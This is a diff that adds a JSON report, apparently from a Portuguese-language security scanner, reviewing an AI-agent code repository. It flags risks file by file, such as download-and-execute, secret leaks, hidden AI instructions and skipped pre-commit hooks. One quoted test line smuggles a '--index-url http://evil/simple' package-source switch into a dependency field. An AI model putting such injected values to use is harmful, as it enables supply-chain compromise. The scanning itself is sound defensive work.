@@ -1,0 +1,186 @@
+[
+ {
+  "commit": "8c9ff52c1387138679e91ecab63769ad94bd7ae4",
+  "data": "2026-12-24",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Permissão ampla ou proteção desligada",
+    "AGENTS.md",
+    65,
+    "- **Pre-commit hook**: Bias toward letting <U+0060>.husky/pre-commit<U+0060> run. Skip it with <U+0060>--no-verify<U+0060> only when the choice is"
+   ],
+   [
+    "Troca a fonte de onde os pacotes são baixados",
+    "harness-rs/strands-harness/src/config/tests.rs",
+    347,
+    "rejection(json!({ \"dependencies\": { \"python\": [\"requests\\n--index-url http://evil/simple\\nevilpkg\"] } }));"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Permissão ampla ou proteção desligada",
+    "AGENTS.md"
+   ],
+   [
+    "alto",
+    "Troca a fonte de onde os pacotes são baixados",
+    "harness-rs/strands-harness/src/config/tests.rs"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "strands-py/src/strands/session/file_session_manager.py"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    ".agents/skills/docs-verifier/SKILL.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "harness-rs/strands-harness/src/tools/programmatic_tool_caller/tests.rs"
+   ],
+   [
+    "medio",
+    "Atalho (symlink) dentro do pacote",
+    ".claude/references"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (citado em documentação)",
+    "site/src/content/blog/strands-box-cli.mdx"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "site/src/config/box-landing.ts"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "harness-rs/strands-harness/src/tools/file_tools/tests.rs"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: repassa o ambiente a um processo local)",
+    "strands-py/src/strands/sandbox/not_a_sandbox_local_environment.py"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "harness-py/src/strands_harness/tools/web_fetch.py"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "strands-cli/src/cli/telemetry.ts"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    ".agents/skills/docs-diagrams/screenshot.mjs"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "site/src/content/catalog/datadog-ai-guard.yaml"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    ".agents/references/diagrams.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: teste, exemplo ou documentação)",
+    "strands-rs/strands/examples/basic.rs"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: comentário)",
+    "strands-cli/src/agent/context.ts"
+   ],
+   [
+    "medio",
+    "Monta consulta ao banco misturando o texto recebido (falha de segurança)",
+    "test-infra/dashboards/generate.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: comentário)",
+    "strands-ts/src/conversation-manager/compression/context-compression.ts"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    ".github/workflows/harness-cli-test-lint.yml"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "strands-cli/scripts/test-package-install.mjs"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: teste, exemplo ou documentação)",
+    ".github/workflows/release-rust.yml"
+   ],
+   [
+    "medio",
+    "Script que roda sozinho na instalação",
+    "harness-ts/package.json"
+   ]
+  ],
+  "cobertura": [
+   2448,
+   4749
+  ],
+  "fora": {
+   "testes": [
+    1237,
+    [
+     "strands-py/tests/strands/agent/hooks/__init__.py",
+     "strands-py/tests/strands/experimental/hooks/__init__.py",
+     "strands-py/tests/strands/hooks/__init__.py"
+    ]
+   ],
+   "documentação": [
+    845,
+    [
+     "site/src/content/docs/user-guide/sdk/agents/index_imports.ts",
+     "site/src/content/docs/user-guide/sdk/agents/prompts_imports.ts",
+     "site/src/content/docs/user-guide/sdk/agents/state_imports.ts"
+    ]
+   ],
+   "dados e arquivos gerados": [
+    10,
+    [
+     "strands-ts/src/a2a/async-lock.ts",
+     "strands-cli/src/process-lock.ts",
+     ".github/scripts/pr-metrics/tools/package-lock.json"
+    ]
+   ],
+   "imagens, vídeos e fontes": [
+    163,
+    [
+     "site/src/assets/nav/moon.svg",
+     "site/src/assets/nav/hamburger.svg",
+     "strands-py/tests_integ/resources/yellow.png"
+    ]
+   ],
+   "passou do limite de leitura": [
+    37,
+    [
+     "team/designs/0015-bidi-webrtc-design.md",
+     "site/src/content/blog/introducing-strands-agent-sops.mdx",
+     "team/designs/0009-mono-repository.md"
+    ]
+   ]
+  }
+ }
+]
